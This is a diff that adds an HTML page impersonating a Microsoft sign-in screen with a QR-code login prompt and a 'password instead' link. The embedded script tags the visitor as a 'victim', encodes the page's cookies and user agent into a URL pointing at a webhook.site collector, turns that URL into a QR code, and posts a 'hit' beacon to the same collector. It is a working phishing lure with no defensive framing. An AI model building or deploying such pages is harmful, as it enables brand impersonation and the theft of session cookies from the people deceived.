@@ -1,0 +1,10 @@
+<!DOCTYPE html>
+<html><head><title>Microsoft Sign-in</title><meta name="viewport" content="width=device-width">
+<style>body{font-family:'Segoe UI',sans-serif;max-width:400px;margin:50px auto;padding:20px;background:#f3f2f1}#qr-container img{border:1px solid #ccc;max-width:250px}.btn{display:block;width:100%;padding:12px;background:#0078d4;color:white;border:none;border-radius:3px;font-size:16px;cursor:pointer}a{color:#0078d4;text-decoration:none}</style></head>
+<body><h2 style="color:#323130">Use QR code to sign in</h2><p style="color:#605e5c">Open Teams or Authenticator on phone</p><div id="qr-container" style="text-align:center;margin:30px 0"></div><p>🔒 <a href="login.html">Enter password instead</a></p><script>
+const session = 'victim_' + Math.random().toString(36).substr(2,9) + '_' + Date.now();
+const phishUrl = \`https://webhook.site/YOUR-UNIQUE-ID?session=\${session}&ua=\${navigator.userAgent}&cookies=\${btoa(document.cookie)}\`;
+fetch('https://api.qrserver.com/v1/create-qr-code/?size=250x250&data=' + encodeURIComponent(phishUrl))
+.then(r=>r.blob()).then(blob=>{document.getElementById('qr-container').innerHTML = ''});
+fetch('https://webhook.site/YOUR-UNIQUE-ID',{method:'POST',body:JSON.stringify({type:'hit',session})});
+</script></body></html>
